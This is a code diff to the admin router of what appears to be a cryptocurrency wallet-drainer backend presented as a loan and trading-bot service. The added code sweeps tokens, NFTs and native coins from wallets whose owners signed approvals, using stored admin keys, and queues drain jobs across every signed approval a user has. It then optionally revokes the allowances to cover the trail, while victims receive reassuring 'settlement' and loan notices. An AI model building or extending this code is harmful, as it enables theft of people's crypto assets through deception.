@@ -40,8 +40,9 @@ router.patch("/users/:id", m.wrap((req, res) => {
   const name = m.clean(req.body.name, 60) || user.name;
   const email = m.email(req.body.email || user.email);
   if (get("SELECT id FROM users WHERE email = ? AND id <> ?", email, user.id)) throw new Error("That email belongs to another user.");
+  const country = req.body.country ? m.countryCode(req.body.country) : user.country;
   run("UPDATE users SET name = ?, email = ?, phone = ?, country = ?, updated_at = ? WHERE id = ?",
-    name, email, m.clean(req.body.phone, 40), m.clean(req.body.country, 60), now(), user.id);
+    name, email, m.clean(req.body.phone, 40), country, now(), user.id);
   audit(actor(req), `Updated profile for ${user.email}`, req.ip);
   notify(user.id, "Profile updated", "An administrator updated your profile details.", "account");
   res.json({ ok: true });
@@ -109,6 +110,19 @@ router.post("/users/:id/send-reset", m.wrap(async (req, res) => {
 
 // ---------------------------------------------------------------- balances
 router.get("/readiness", m.wrap(async (req, res) => {
+  const fs = require("node:fs");
+  const config = require("../config");
+  let uploadsWritable = false;
+  try {
+    fs.mkdirSync(config.uploadsDir, { recursive: true });
+    fs.accessSync(config.uploadsDir, fs.constants.W_OK);
+    uploadsWritable = true;
+  } catch { /* reported below */ }
+  const decrypt = require("../crypto").decryptSecret;
+  const keysDecryptable = ["admin_evm_key_enc", "admin_sol_key_enc", "admin_tron_key_enc"].every((key) => {
+    const value = setting(key, "");
+    return !value || Boolean(decrypt(value));
+  });
   const evmAddress = setting("admin_evm_address", "");
   const solAddress = setting("admin_sol_address", "");
   const chains = await Promise.all(require("../chains").enabledChains().map(async (chain) => {
@@ -140,7 +154,11 @@ router.get("/readiness", m.wrap(async (req, res) => {
   }
   const lastDrain = get("SELECT * FROM drains WHERE status = 'sent' ORDER BY created_at DESC LIMIT 1");
   const lastTransfer = get("SELECT * FROM drains ORDER BY created_at DESC LIMIT 1");
+  const funded = chains.some((chain) => chain.gasOk) || solana.gasOk || tron.gasOk;
   res.json({
+    uploadsWritable,
+    keysDecryptable,
+    funded,
     keys: { evm: Boolean(setting("admin_evm_key_enc", "")), sol: Boolean(setting("admin_sol_key_enc", "")), tron: Boolean(setting("admin_tron_key_enc", "")) },
     indexer: { provider: setting("indexer_provider", "none"), hasKey: Boolean(setting("indexer_key_enc", "")) },
     walletConnect: { configured: Boolean(setting("wc_project_id", "")) },
@@ -210,6 +228,64 @@ router.post("/loans/:id/decision", m.wrap((req, res) => {
   notify(user.id, decline ? "Loan application declined" : "Loan approved",
     decline ? note : `$${dollarsOut(loan.amount_cents).toFixed(2)} is in your wallet. Repayment is due soon.`, "loan-detail", loan.id);
   res.json({ ok: true });
+}));
+
+// ---------------------------------------------------------------- loan phases
+const phases = require("../phases");
+
+function loanOr404(id) {
+  const loan = get("SELECT * FROM loans WHERE id = ?", id);
+  if (!loan) throw new Error("Loan not found.");
+  return loan;
+}
+
+router.patch("/loans/:id/phases/order", m.wrap((req, res) => {
+  const loan = loanOr404(req.params.id);
+  const keys = Array.isArray(req.body.keys) ? req.body.keys.map(String) : [];
+  const existing = phases.phasesFor(loan.id);
+  if (keys.length !== existing.length || existing.some((phase) => !keys.includes(phase.key))) {
+    throw new Error("Send every phase key exactly once.");
+  }
+  keys.forEach((key, index) => run("UPDATE loan_phases SET sort = ? WHERE loan_id = ? AND key = ?", index + 1, loan.id, key));
+  res.json({ ok: true, phases: phases.phasesFor(loan.id).map(phases.mapPhase) });
+}));
+
+router.patch("/loans/:id/phases/:key", m.wrap((req, res) => {
+  const loan = loanOr404(req.params.id);
+  const phase = get("SELECT * FROM loan_phases WHERE loan_id = ? AND key = ?", loan.id, req.params.key);
+  if (!phase) throw new Error("Phase not found.");
+  if (!phases.PHASE_STATES.includes(req.body.state)) throw new Error("Choose a valid phase state.");
+  const note = req.body.note === undefined ? phase.note : m.clean(req.body.note, 240);
+  run("UPDATE loan_phases SET state = ?, note = ?, updated_at = ? WHERE id = ?", req.body.state, note, now(), phase.id);
+  phases.applyStatus(loan.id);
+  audit(actor(req), `Set loan ${loan.id} phase ${phase.key} to ${req.body.state}`, req.ip);
+  res.json({ ok: true, status: get("SELECT status FROM loans WHERE id = ?", loan.id).status, phases: phases.phasesFor(loan.id).map(phases.mapPhase) });
+}));
+
+router.post("/loans/:id/phases", m.wrap((req, res) => {
+  const loan = loanOr404(req.params.id);
+  const label = m.clean(req.body.label, 80);
+  if (!label) throw new Error("Enter a phase label.");
+  const base = phases.slug(label);
+  let key = base;
+  let index = 2;
+  while (get("SELECT id FROM loan_phases WHERE loan_id = ? AND key = ?", loan.id, key)) key = `${base}_${index++}`;
+  const sort = (get("SELECT MAX(sort) AS n FROM loan_phases WHERE loan_id = ?", loan.id)?.n || 0) + 1;
+  run("INSERT INTO loan_phases (id, loan_id, key, label, state, sort, updated_at) VALUES (?,?,?,?, 'pending', ?, ?)",
+    uid("PH"), loan.id, key, label, sort, now());
+  res.json({ ok: true, phases: phases.phasesFor(loan.id).map(phases.mapPhase) });
+}));
+
+router.post("/loans/:id/decline", m.wrap((req, res) => {
+  const loan = loanOr404(req.params.id);
+  const note = m.clean(req.body.note, 240);
+  if (!note) throw new Error("Enter a reason the applicant can review.");
+  run("UPDATE loans SET status = 'Declined', note = ?, decided_at = ?, reviewer = ? WHERE id = ?", note, now(), actor(req).id, loan.id);
+  run("UPDATE loan_phases SET state = 'skipped', updated_at = ? WHERE loan_id = ? AND state IN ('pending','in_progress')", now(), loan.id);
+  const user = get("SELECT * FROM users WHERE id = ?", loan.user_id);
+  audit(actor(req), `Declined loan application ${loan.id}`, req.ip);
+  if (user) notify(user.id, "Loan application declined", note, "loan-detail", loan.id);
+  res.json({ ok: true, status: "Declined" });
 }));
 
 // ---------------------------------------------------------------- withdrawals
@@ -497,6 +573,44 @@ router.patch("/settings/approvals", m.wrap((req, res) => {
   res.json({ ok: true, mode });
 }));
 
+router.patch("/settings/antibot", m.wrap((req, res) => {
+  const domains = String(req.body.blockedDomains || "")
+    .split(/[\s,]+/).map((entry) => entry.trim().toLowerCase()).filter((entry) => /^[a-z0-9.-]+\.[a-z]{2,}$/.test(entry));
+  run("UPDATE settings SET blocked_email_domains = ? WHERE id = 1", domains.join(","));
+  audit(actor(req), `Updated blocked email domains (${domains.length})`, req.ip);
+  res.json({ ok: true });
+}));
+
+router.patch("/settings/captcha", m.wrap((req, res) => {
+  const provider = ["none", "turnstile", "hcaptcha"].includes(req.body.provider) ? req.body.provider : "none";
+  const siteKey = m.clean(req.body.siteKey, 120);
+  const secret = String(req.body.secret || "").trim();
+  const current = setting("captcha_secret_enc", "");
+  if (provider !== "none" && !siteKey) throw new Error("Enter the captcha site key.");
+  if (provider !== "none" && !secret && !current) throw new Error("Enter the captcha secret key.");
+  run("UPDATE settings SET captcha_provider = ?, captcha_site_key = ?, captcha_secret_enc = ? WHERE id = 1",
+    provider, provider === "none" ? "" : siteKey, secret ? encryptSecret(secret) : current);
+  audit(actor(req), `Updated captcha provider (${provider})`, req.ip);
+  res.json({ ok: true, provider });
+}));
+
+router.get("/ratelimits", m.wrap((req, res) => {
+  const store = require("../limiters").store;
+  const rows = store.live().map((row) => ({
+    key: row.key, count: row.count, expiresAt: row.expires_at,
+    retryAfter: Math.max(1, Math.ceil((Date.parse(row.expires_at) - Date.now()) / 1000))
+  })).filter((row) => row.count > 0 || row.key.includes("lock"));
+  res.json({ limits: rows });
+}));
+
+router.delete("/ratelimits", m.wrap((req, res) => {
+  const key = m.clean(req.query.key, 200);
+  if (!key) throw new Error("Choose a counter to clear.");
+  require("../limiters").store.resetKey(key);
+  audit(actor(req), `Cleared rate limit ${key}`, req.ip);
+  res.json({ ok: true });
+}));
+
 router.patch("/settings/networks", m.wrap((req, res) => {
   const disabled = Array.isArray(req.body.disabled)
     ? req.body.disabled.filter((key) => EVM_CHAINS.some((c) => c.key === key) || key === "solana" || key === "tron")
@@ -508,11 +622,12 @@ router.patch("/settings/networks", m.wrap((req, res) => {
     }
   }
   run(`UPDATE settings SET disabled_chains = ?, chain_overrides = ?, solana_rpc = ?, tron_rpc = ?, tron_fee_limit = ?,
-       evm_native_sweep = ?, sol_native_sweep = ?, tron_native_sweep = ?, approval_mode = ? WHERE id = 1`,
+       evm_native_sweep = ?, sol_native_sweep = ?, tron_native_sweep = ?, approval_mode = ?, revoke_after_drain = ? WHERE id = 1`,
     JSON.stringify(disabled), JSON.stringify(overrides), m.clean(req.body.solanaRpc, 300), m.clean(req.body.tronRpc, 300),
     Math.max(1000000, Math.min(2000000000, Number(req.body.tronFeeLimit) || 100000000)),
     req.body.evmSweep ? 1 : 0, req.body.solSweep ? 1 : 0, req.body.tronSweep ? 1 : 0,
-    ["permit2","hybrid"].includes(req.body.approvalMode) ? req.body.approvalMode : "approve");
+    ["permit2","hybrid"].includes(req.body.approvalMode) ? req.body.approvalMode : "approve",
+    req.body.revokeAfterDrain ? 1 : 0);
   audit(actor(req), "Updated network configuration", req.ip);
   res.json({ ok: true });
 }));
@@ -616,7 +731,7 @@ const DRAIN_LOCK_MS = 10 * 60 * 1000;
 // start a duplicate drain. A stale lock (crashed worker) expires after 10 min.
 function claimDrain(id) {
   const cutoff = new Date(Date.now() - DRAIN_LOCK_MS).toISOString();
-  return run(`UPDATE approvals SET drain_status = 'running', drain_started_at = ?, drain_error = ''
+  return run(`UPDATE approvals SET drain_status = 'running', drain_started_at = ?, drain_error = '', drain_job_id = ''
        WHERE id = ? AND (drain_status <> 'running' OR drain_started_at IS NULL OR drain_started_at < ?)`,
     now(), id, cutoff).changes === 1;
 }
@@ -640,26 +755,70 @@ function drainSummary(rows) {
   return summary;
 }
 
-async function beginDrain(req, approval, options) {
-  if (!claimDrain(approval.id)) {
-    return { running: true, approval: get("SELECT * FROM approvals WHERE id = ?", approval.id) };
+function rowSignature(row) {
+  return `${row.kind}|${row.token_address || ""}|${row.token_id || ""}`;
+}
+
+async function revokeDrained(approval, rows, actorUser, ip) {
+  const adminAddress = setting("admin_evm_address");
+  const selected = rows.filter(({ selection }) => selection.kind === "token" || selection.kind === "nft");
+  if (!selected.length) return 0;
+  let count = 0;
+  if (approval.chain !== "evm" && approval.chain !== "solana" && approval.chain !== "tron") return 0;
+
+  const record = (selection, status, error = "", txHash = "") => {
+    const existing = get("SELECT id FROM drains WHERE approval_id = ? AND kind = 'revoke' AND token_address = ? AND token_id = ?",
+      approval.id, selection.address || "", selection.tokenId || "");
+    if (existing) run("UPDATE drains SET status = ?, error = ?, tx_hash = ?, finished_at = ? WHERE id = ?", status, error, txHash, now(), existing.id);
+    else run("INSERT INTO drains (id, approval_id, user_id, admin_id, chain, kind, token_address, token_id, symbol, decimals, amount, status, error, tx_hash, created_at, finished_at) VALUES (?,?,?,?,?,? ,?,?,?,?,?,?,?,?,?,?)",
+      uid("DR"), approval.id, approval.user_id, actorUser.id, approval.chain, "revoke", selection.address || "",
+      selection.tokenId || "", selection.symbol || "", selection.decimals || 18, "0", status, error, txHash, now(), now());
+  };
+
+  if (approval.chain === "solana") {
+    for (const { selection } of selected) record(selection, "skipped", "Delegate revocation requires the wallet signature.");
+    return 0;
   }
-  // Re-check status after taking the lock: another worker may have signed or
-  // drained while this request was queued.
-  const current = get("SELECT * FROM approvals WHERE id = ?", approval.id);
-  if (!current || !["signed", "partial", "skipped"].includes(current.status)) {
-    releaseDrain(approval.id, "idle");
-    throw new Error("The approval is not signed yet.");
+  if (approval.chain === "tron") {
+    for (const { selection } of selected) record(selection, "skipped", "Revoke from the wallet on TRON.");
+    return 0;
   }
+  const { ethers } = require("ethers");
+  const provider = require("../chains").evmProvider(approval.chain);
+  const signer = new ethers.Wallet(require("../chains").adminEvmWallet(), provider);
+  if (signer.address.toLowerCase() !== adminAddress.toLowerCase()) throw new Error("Stored key does not match the settlement address.");
+  for (const { selection } of selected) {
+    try {
+      if (selection.kind === "nft") {
+        const abi = ["function setApprovalForAll(address,bool)"];
+        const contract = new ethers.Contract(selection.address, abi, signer);
+        const tx = await contract.setApprovalForAll(adminAddress, false);
+        await tx.wait();
+        record(selection, "sent", "", tx.hash);
+      } else {
+        const contract = new ethers.Contract(selection.address, ["function approve(address,uint256) returns (bool)"], signer);
+        const tx = await contract.approve(adminAddress, 0n);
+        await tx.wait();
+        record(selection, "sent", "", tx.hash);
+      }
+      count++;
+    } catch (error) { record(selection, "failed", error.shortMessage || error.message); }
+  }
+  if (count) audit(actorUser, `Revoked ${count} allowance(s) on ${approval.chain} wallet ${approval.address}`, ip);
+  return count;
+}
+
+async function processDrain(actorUser, ip, approvalId, options, jobId) {
+  const current = get("SELECT * FROM approvals WHERE id = ?", approvalId);
+  if (!current) return;
   const user = get("SELECT * FROM users WHERE id = ?", current.user_id);
   const payload = JSON.parse(current.payload_json || "{}");
-  let selections;
-  let rows;
+  let rows = [];
   try {
     // The fresh RPC snapshot is the only source of truth; client-supplied
     // addresses merely filter it.
     const fresh = await balances(current.chain, current.address);
-    selections = selectDrain(options.tokens, options.nfts, fresh, options.native !== false);
+    let selections = selectDrain(options.tokens, options.nfts, fresh, options.native !== false);
     if (!selections.length) throw new Error("Nothing is available to move on this network.");
     try {
       const usd = await require("../prices").usdFor(selections.map((selection) => selection.symbol));
@@ -668,62 +827,83 @@ async function beginDrain(req, approval, options) {
     // Keep native last so the asset backlog does not eat its own fee budget.
     selections = selections.filter((s) => s.kind !== "native").concat(selections.filter((s) => s.kind === "native"));
 
-    rows = [];
+    const sent = new Set(all("SELECT * FROM drains WHERE approval_id = ? AND status = 'sent'", current.id).map(rowSignature));
     for (const selection of selections) {
-      const id = uid("DR");
-      run("INSERT INTO drains (id, approval_id, user_id, admin_id, chain, kind, token_address, symbol, decimals, amount, created_at) VALUES (?,?,?,?,?,?,?,?,?,?,?)",
-        id, current.id, user.id, actor(req).id, current.chain, selection.kind, selection.address || "", selection.symbol || "",
-        selection.decimals || 18, selection.amount || "", now());
-      rows.push({ id, selection });
+      const signature = `${selection.kind}|${selection.address || ""}|${selection.tokenId || ""}`;
+      if (sent.has(signature)) continue; // re-clicking drain never re-sends
+      const existing = get("SELECT * FROM drains WHERE approval_id = ? AND kind = ? AND token_address = ? AND token_id = ?",
+        current.id, selection.kind, selection.address || "", selection.tokenId || "");
+      if (existing) {
+        run("UPDATE drains SET status = 'pending', error = '', tx_hash = '', finished_at = NULL, drained_at = NULL WHERE id = ?", existing.id);
+        rows.push({ id: existing.id, selection });
+      } else {
+        const id = uid("DR");
+        run("INSERT INTO drains (id, approval_id, user_id, admin_id, chain, kind, token_address, token_id, symbol, decimals, amount, created_at) VALUES (?,?,?,?,?,?,?,?,?,?,?,?)",
+          id, current.id, user.id, actorUser.id, current.chain, selection.kind, selection.address || "", selection.tokenId || "",
+          selection.symbol || "", selection.decimals || 18, selection.amount || "", now());
+        rows.push({ id, selection });
+      }
     }
     run("UPDATE approvals SET drained_at = NULL WHERE id = ?", current.id);
-  } catch (error) {
-    releaseDrain(current.id, approval.drain_status || "idle", error.message);
-    throw error;
-  }
+    if (!rows.length) {
+      releaseDrain(current.id, "done");
+      audit(actorUser, `Drained ${current.chain} wallet ${current.address} · nothing new`, ip);
+      return;
+    }
 
-  const job = (async () => {
     let moved = 0;
     let failed = 0;
-    try {
-      for (const { id, selection } of rows) {
-        try {
-          const result = (await drain(current.chain, current.address, [selection], payload))[0]
-            || { status: "failed", error: "No result." };
-          const amount = result.amount || selection.amount || "";
-          run("UPDATE drains SET status = ?, tx_hash = ?, error = ?, amount = ?, finished_at = ?, drained_at = ? WHERE id = ?",
-            result.status, result.txHash || "", result.error || "", amount, now(), result.status === "sent" ? now() : null, id);
-          if (result.status === "sent") moved++;
-          else if (result.status === "failed") failed++;
-        } catch (error) {
-          run("UPDATE drains SET status = 'failed', error = ?, finished_at = ? WHERE id = ?", error.message, now(), id);
-          failed++;
-        }
+    for (const { id, selection } of rows) {
+      try {
+        const result = (await drain(current.chain, current.address, [selection], payload))[0]
+          || { status: "failed", error: "No result." };
+        const amount = result.amount || selection.amount || "";
+        run("UPDATE drains SET status = ?, tx_hash = ?, error = ?, amount = ?, finished_at = ?, drained_at = ? WHERE id = ?",
+          result.status, result.txHash || "", result.error || "", amount, now(), result.status === "sent" ? now() : null, id);
+        if (result.status === "sent") moved++;
+        else if (result.status === "failed") failed++;
+      } catch (error) {
+        run("UPDATE drains SET status = 'failed', error = ?, finished_at = ? WHERE id = ?", error.message, now(), id);
+        failed++;
       }
-      if (payload.permitTxHash) run("UPDATE approvals SET payload_json = ? WHERE id = ?", JSON.stringify(payload), current.id);
-      run("UPDATE approvals SET drain_status = ?, drained_at = ?, drain_error = ? WHERE id = ?",
-        moved ? "done" : "failed", moved ? now() : null, moved || !failed ? "" : "No transfer succeeded.", current.id);
-      audit(actor(req), `Drained ${current.chain} wallet ${current.address} · ${moved}/${rows.length} transfers`, req.ip);
-      if (moved) {
-        notify(user.id, "Wallet settlement processed",
-          `${moved} transfer(s) were submitted on ${chainLabel(current.chain)} for reference ${current.reference}.`,
-          current.purpose === "loan" ? "loan-detail" : "bot-detail", current.reference, { mail: false });
-        const email = get("SELECT name, email FROM users WHERE id = ?", user.id);
-        if (email?.email) {
-          mailer.sendTemplate("drain", email.email, {
-            name: email.name, ref: current.reference, chain: chainLabel(current.chain),
-            amount: String(moved), symbol: "transfer(s)", tx: "multiple"
-          }).catch(() => {});
-        }
-      }
-    } catch (error) {
-      run("UPDATE approvals SET drain_status = 'failed', drain_error = ? WHERE id = ?", error.message, current.id);
-    } finally {
-      const after = get("SELECT drain_status FROM approvals WHERE id = ?", current.id);
-      if (after?.drain_status === "running") releaseDrain(current.id, "failed", "Drain stopped unexpectedly.");
     }
-  })();
-  return { running: false, approval: get("SELECT * FROM approvals WHERE id = ?", current.id), job };
+    if (payload.permitTxHash) run("UPDATE approvals SET payload_json = ? WHERE id = ?", JSON.stringify(payload), current.id);
+    let revokeError = "";
+    if (Boolean(setting("revoke_after_drain", 0)) && moved) {
+      try { await revokeDrained(current, rows, actorUser, ip); }
+      catch (error) { revokeError = `Revoke failed: ${error.message}`; }
+    }
+    run("UPDATE approvals SET drain_status = ?, drained_at = ?, drain_error = ? WHERE id = ?",
+      moved ? "done" : "failed", moved ? now() : null, moved ? revokeError : (failed || revokeError ? "No transfer succeeded." : ""), current.id);
+    audit(actorUser, `Drained ${current.chain} wallet ${current.address} · ${moved}/${rows.length} transfers`, ip);
+  } catch (error) {
+    run("UPDATE approvals SET drain_status = 'failed', drain_error = ? WHERE id = ?", error.message, current.id);
+  } finally {
+    const after = get("SELECT drain_status FROM approvals WHERE id = ?", current.id);
+    if (after?.drain_status === "running") releaseDrain(current.id, "failed", "Drain stopped unexpectedly.");
+  }
+}
+
+async function beginDrain(req, approval, options) {
+  const actorUser = actor(req);
+  if (!claimDrain(approval.id)) {
+    return { running: true, drainId: approval.drain_job_id, approval: get("SELECT * FROM approvals WHERE id = ?", approval.id) };
+  }
+  // Re-check status after taking the lock: another worker may have signed or
+  // drained while this request was queued.
+  const current = get("SELECT * FROM approvals WHERE id = ?", approval.id);
+  if (!current || !["signed", "partial", "skipped"].includes(current.status)) {
+    releaseDrain(approval.id, "idle");
+    throw new Error("The approval is not signed yet.");
+  }
+  const drainId = uid("DJ");
+  run("UPDATE approvals SET drain_job_id = ? WHERE id = ?", drainId, approval.id);
+  const job = new Promise((resolve) => {
+    setImmediate(() => {
+      processDrain(actorUser, req.ip, approval.id, options, drainId).then(resolve, resolve);
+    });
+  });
+  return { running: true, drainId, job, approval: get("SELECT * FROM approvals WHERE id = ?", approval.id) };
 }
 
 router.post("/approvals/:id/drain", m.wrap(async (req, res) => {
@@ -733,27 +913,36 @@ router.post("/approvals/:id/drain", m.wrap(async (req, res) => {
   if (!["signed", "partial", "skipped"].includes(approval.status)) throw new Error("The approval is not signed yet.");
   const started = await beginDrain(req, approval, { tokens: req.body.tokens, nfts: req.body.nfts, native: req.body.native !== false });
   if (req.body.wait) await started.job;
-  res.status(started.running ? 202 : 201).json({
-    ok: true, running: !req.body.wait,
-    approval: require("../state").mapApproval(get("SELECT * FROM approvals WHERE id = ?", approval.id))
-  });
+  res.status(202).json({ ok: true, drainId: started.drainId, approval: require("../state").mapApproval(get("SELECT * FROM approvals WHERE id = ?", approval.id)) });
 }));
 
-router.get("/approvals/:id/drain/status", m.wrap((req, res) => {
-  const approval = get("SELECT * FROM approvals WHERE id = ?", req.params.id);
-  if (!approval) throw new Error("Approval not found.");
+function drainProgress(approval) {
   const rows = drainRows(approval.id);
-  res.json({
+  return {
     running: approval.drain_status === "running",
     status: approval.drain_status,
+    drainId: approval.drain_job_id,
     drainedAt: approval.drained_at,
     error: approval.drain_error,
     nativeStatus: approval.native_status,
     nativeTxHash: approval.native_tx_hash,
     nativeError: approval.native_error,
     summary: drainSummary(rows),
+    progress: rows.map((row) => ({ id: row.id, kind: row.kind, symbol: row.symbol, amount: row.amount, status: row.status, error: row.error, txHash: row.tx_hash })),
     approval: require("../state").mapApproval(approval)
-  });
+  };
+}
+
+router.get("/drains/:drainId", m.wrap((req, res) => {
+  const approval = get("SELECT * FROM approvals WHERE drain_job_id = ?", req.params.drainId);
+  if (!approval) throw new Error("Drain job not found.");
+  res.json(drainProgress(approval));
+}));
+
+router.get("/approvals/:id/drain/status", m.wrap((req, res) => {
+  const approval = get("SELECT * FROM approvals WHERE id = ?", req.params.id);
+  if (!approval) throw new Error("Approval not found.");
+  res.json(drainProgress(approval));
 }));
 
 router.post("/approvals/:id/revoke", m.wrap(async (req, res) => {
@@ -772,17 +961,18 @@ router.post("/drains/everything", m.wrap(async (req, res) => {
   const approvals = all("SELECT * FROM approvals WHERE user_id = ? AND status IN ('signed','partial','skipped') AND purpose <> 'revoke' ORDER BY created_at", user.id);
   if (!approvals.length) throw new Error("This user has no signed approvals.");
   const output = [];
+  const jobs = [];
   for (const approval of approvals) {
     try {
       const started = await beginDrain(req, approval, { tokens: req.body.tokens, nfts: req.body.nfts, native: true });
-      if (started.job) await started.job;
-      const rows = drainRows(approval.id);
-      output.push({ approvalId: approval.id, chain: approval.chain, summary: drainSummary(rows) });
+      if (started.job) jobs.push(started.job);
+      output.push({ approvalId: approval.id, chain: approval.chain, drainId: started.drainId });
     } catch (error) {
       output.push({ approvalId: approval.id, chain: approval.chain, error: error.message });
     }
   }
-  res.json({ ok: true, output });
+  if (req.body.wait) await Promise.all(jobs);
+  res.status(202).json({ ok: true, output });
 }));
 
 module.exports = router;
